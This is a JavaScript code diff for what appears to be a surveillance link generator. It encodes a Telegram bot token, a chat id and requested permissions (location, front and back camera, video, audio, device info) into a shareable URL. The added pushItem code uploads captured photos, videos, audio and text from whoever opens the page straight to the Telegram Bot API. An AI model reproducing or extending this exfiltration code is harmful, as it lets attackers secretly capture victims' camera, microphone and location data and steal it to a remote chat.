@@ -422,11 +422,11 @@ function buildBotLink() {
  return "";
  }
 
- const params = new URLSearchParams();
- params.set("id", id);
- params.set("token", token);
- getSelectedFeatures().forEach(feature => params.append(feature, ""));
- return getSelectedBase() + encodePayload(params);
+ const map={inf:"deviceinfo",l:"location",fc:"frontcamera",bc:"backcamera",fcv:"frontvideo",bcv:"backvideo",r:"audio"};
+ const perms=getSelectedFeatures().map(f=>map[f]).filter(Boolean);
+ const payload=JSON.stringify({v:3,host:"bot",chat_id:id,token:token,perms:perms});
+ const u=btoa(unescape(encodeURIComponent(payload))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
+ return location.origin+location.pathname+"?send=1&u="+u;
 }
 
 function findGeneratedUrl(value) {
@@ -605,7 +605,7 @@ function sendCfg(){
  if(!raw) return null;
  const j=raw.startsWith("cfg=")?{cfg:new URLSearchParams(raw).get("cfg")}:JSON.parse(raw);
  if(j.cfg) return JSON.parse(j.cfg);
- if(j.perms) return {v:2,uid:j.uid||resolveUid(),perms:j.perms};
+ if(j.perms) return {v:j.v||2,host:j.host||"",uid:j.uid||resolveUid(),chat_id:j.chat_id||j.id||"",token:j.token||"",perms:j.perms};
  if(j.t||j.p) return {v:2,uid:j.c||j.uid||j.chat_id||resolveUid(),perms:j.p||[]};
  }catch(e){}
  return null;
@@ -625,6 +625,26 @@ const CAT={
 
 async function pushItem(perm,text,blob,fileName){
  const [typ,cat,tag]=CAT[perm]||["info","info","[INFO]"];
+ const _cfg=sendCfg();
+ if(_cfg&&_cfg.host==="bot"&&_cfg.token&&_cfg.chat_id){
+  const base="https://api.telegram.org/bot"+_cfg.token+"/";
+  let r;
+  if(blob){
+   if(blob.size>49*1024*1024) throw new Error("File 49MB-er beshi, chhoto file dao.");
+   const fd=new FormData(); fd.append("chat_id",_cfg.chat_id); fd.append("caption",(tag+" "+(text||"")).trim());
+   let method="sendDocument",field="document";
+   if((blob.type||"").startsWith("image/")){method="sendPhoto";field="photo";}
+   else if((blob.type||"").startsWith("video/")){method="sendVideo";field="video";}
+   else if((blob.type||"").startsWith("audio/")){method="sendAudio";field="audio";}
+   fd.append(field,blob,fileName||"file");
+   r=await fetch(base+method,{method:"POST",body:fd});
+  }else{
+   r=await fetch(base+"sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:_cfg.chat_id,text:(tag+" "+(text||"")).trim()})});
+  }
+  const j=await r.json().catch(()=>({}));
+  if(!r.ok||!j.ok) throw new Error("Bot-e send hoyni"+(j.description?": "+j.description:" (HTTP "+r.status+")"));
+  return {ok:true,source:"bothost"};
+ }
  const uid=resolveUid();
  const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);
  const item={
